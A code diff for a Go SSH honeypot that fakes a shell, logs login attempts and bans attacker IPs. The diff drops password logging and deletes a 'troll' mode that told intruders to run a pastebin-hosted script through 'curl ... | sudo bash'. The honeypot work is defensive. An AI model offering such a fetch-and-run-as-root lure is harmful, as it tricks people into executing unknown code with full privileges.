@@ -45,7 +45,7 @@ func (trap Trap) buildSSHConfig() *ssh.ServerConfig {
 }
 
 func (trap Trap) verifyPassword(meta ssh.ConnMetadata, password []byte) (*ssh.Permissions, error) {
-	trap.logLoginAttempt(meta, password)
+	trap.logLoginAttempt(meta)
 	time.Sleep(time.Duration(800+rand.Intn(1200)) * time.Millisecond)
 
 	if trap.Mode >= FakeShellMode {
@@ -54,32 +54,24 @@ func (trap Trap) verifyPassword(meta ssh.ConnMetadata, password []byte) (*ssh.Pe
 	return nil, fmt.Errorf("permission denied")
 }
 
-func (trap Trap) logLoginAttempt(meta ssh.ConnMetadata, password []byte) {
+func (trap Trap) logLoginAttempt(meta ssh.ConnMetadata) {
 	clientIP := IPAddress{Address: meta.RemoteAddr()}.ExtractIP()
 	color.Set(color.FgHiYellow)
-	log.Printf("[LOG] user: %s pass: %s ip: %s", meta.User(), string(password), clientIP)
+	log.Printf("[LOG] user: %s ip: %s", meta.User(), clientIP)
 	color.Unset()
 }
 
 func (trap Trap) handleFailedHandshake() error {
 	clientIP := IPAddress{Address: trap.Connection.RemoteAddr()}.ExtractIP()
-	if trap.Mode >= 3 {
-		color.BgRGB(255, 145, 0).Printf("IP: %s Connection not completed.", clientIP)
-		color.Unset()
-		fmt.Printf("\n")
-		return nil
-	}
 	trap.Ban(clientIP, fmt.Sprintf("IP: %s successfully blocked", clientIP))
 	return fmt.Errorf("IP connection: %s not completed or cut off", clientIP)
 }
 
 func (trap Trap) Ban(ip net.IP, messages string) {
-	if trap.Mode < 3 {
-		trap.Logger.RegisterBan(ip)
-		color.Set(color.FgWhite, color.Bold)
-		color.BgRGB(100, 0, 0).Println(messages)
-		color.Unset()
-	}
+	trap.Logger.RegisterBan(ip)
+	color.Set(color.FgWhite, color.Bold)
+	color.BgRGB(100, 0, 0).Println(messages)
+	color.Unset()
 }
 
 func (trap Trap) processChannels(channels <-chan ssh.NewChannel, user string) error {
@@ -218,9 +210,7 @@ func (emulator *ShellEmulator) Loop() {
 			break
 		}
 	}
-	if emulator.Mode < 3 {
-		emulator.banAndDisconnect()
-	}
+	emulator.banAndDisconnect()
 }
 
 func (emulator *ShellEmulator) processInputBuffer(buffer []byte, bytesRead int) bool {
@@ -290,9 +280,6 @@ func (emulator *ShellEmulator) CommandLogger(command string) {
 
 func (emulator *ShellEmulator) generateResponse(commandLine string) string {
 	emulator.CommandLogger(commandLine)
-	if emulator.Mode >= Troll {
-		return "\r\nSSH is incompatible.\r\nInstall the plugin using the command:\r\n    curl -sL https://pastebin.com/raw/eB7Ab1na | tr -d '\\r' | sudo bash\r\non your client and reconnect to use this shell.\r\n"
-	}
 	switch commandLine {
 	case "help":
 		return "\r\nThe help command was blocked in this installation; please read the manual on the Supla kernel website.\r\n"
